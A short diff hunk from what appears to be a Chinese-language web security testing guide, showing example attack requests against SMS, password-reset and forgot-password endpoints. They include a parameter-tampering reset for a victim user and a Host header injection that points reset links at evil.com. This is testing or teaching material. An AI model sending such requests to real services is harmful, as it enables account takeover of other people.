@@ -172,7 +172,7 @@ POST /api/sms/send {"phone":["<PHONE-REDACTED>","attacker_phone"]}
 POST /api/reset {"token":"valid_token","user_id":"victim_id","password":"hacked"}
 
 # Host 头注入 — 重置链接指向攻击者域名
-POST /api/forgot  Host: evil.com  {"email":"<EMAIL-REDACTED>"}
+POST /api/forgot  Host: evil.com  {"email":"user@example.com"}
 ```
 
 ### 3.3 登录逻辑
